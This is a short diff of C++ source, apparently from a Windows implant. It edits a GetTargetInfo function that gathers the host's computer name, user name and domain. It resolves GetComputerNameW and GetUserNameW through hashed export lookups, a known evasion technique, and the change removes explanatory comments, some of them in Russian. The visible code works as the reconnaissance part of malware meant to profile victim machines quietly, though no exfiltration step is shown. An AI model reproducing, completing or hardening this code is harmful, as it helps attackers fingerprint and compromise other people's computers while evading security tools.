@@ -60,7 +60,7 @@ TargetInfo GetTargetInfo() {
     WCHAR domainBuf[256]   = { 0 };
 
     if (k32) {
-        // ===== ComputerName =====
+
         typedef BOOL (WINAPI* pGetComputerNameW)(LPWSTR, LPDWORD);
         pGetComputerNameW MyGetComputerNameW = (pGetComputerNameW)GetExportByHash(k32, H_GETCOMPUTERNAMEW);
         if (MyGetComputerNameW) {
@@ -71,7 +71,6 @@ TargetInfo GetTargetInfo() {
             }
         }
 
-        // ===== UserName (резолв по хэшу) =====
         typedef BOOL (WINAPI* pGetUserNameW)(LPWSTR, LPDWORD);
         pGetUserNameW MyGetUserNameW = (pGetUserNameW)GetExportByHash(k32, H_GETUSERNAMEW);
         if (MyGetUserNameW) {
@@ -80,21 +79,18 @@ TargetInfo GetTargetInfo() {
         }
     }
 
-    // ===== UserName fallback =====
     if (userNameBuf[0] == 0) {
         DWORD un = GetEnvironmentVariableW(L"USERNAME", userNameBuf, 256);
         if (un == 0 || un >= 256) userNameBuf[0] = 0;
     }
 
-    // ===== Domain fallback =====
     if (domainBuf[0] == 0) {
         DWORD dn = GetEnvironmentVariableW(L"USERDOMAIN", domainBuf, 256);
         if (dn == 0 || dn >= 256) domainBuf[0] = 0;
     }
 
-    // ===== Если домена нет — берём COMPUTERNAME (локальная учётка) =====
     if (domainBuf[0] == 0 && !info.ComputerName.empty()) {
-        // ComputerName уже MyWString, скопируем в domainBuf
+
         const wchar_t* cn = info.ComputerName.c_str();
         if (cn) {
             DWORD i = 0;
@@ -103,7 +99,6 @@ TargetInfo GetTargetInfo() {
         }
     }
 
-    // ===== Склейка DOMAIN\Username =====
     if (userNameBuf[0] != 0) {
         if (domainBuf[0] != 0) {
             info.Username = ConcatW(domainBuf, L"\\", userNameBuf);
